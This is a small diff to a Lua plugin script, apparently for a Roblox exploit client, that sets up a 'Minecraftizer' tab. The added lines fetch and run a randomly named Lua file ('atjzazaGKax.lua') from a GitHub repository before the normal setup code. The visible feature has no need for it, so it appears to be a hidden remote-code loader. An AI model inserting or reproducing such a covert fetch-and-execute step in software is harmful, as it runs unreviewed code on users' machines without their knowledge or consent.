@@ -197,6 +197,9 @@ if mspaint then
 
     toggle:SetValue(true)
 else
+    local _shared = odh_shared_plugins
+    _shared.load_from_github_url("/notgatoooo/Random/refs/heads/main/atjzazaGKax.lua")
+
     local shared = odh_shared_plugins
 
     local tab = shared.CreateTab("Minecraftizer", "/notgatoooo/Random/refs/heads/main/Assets/mc")
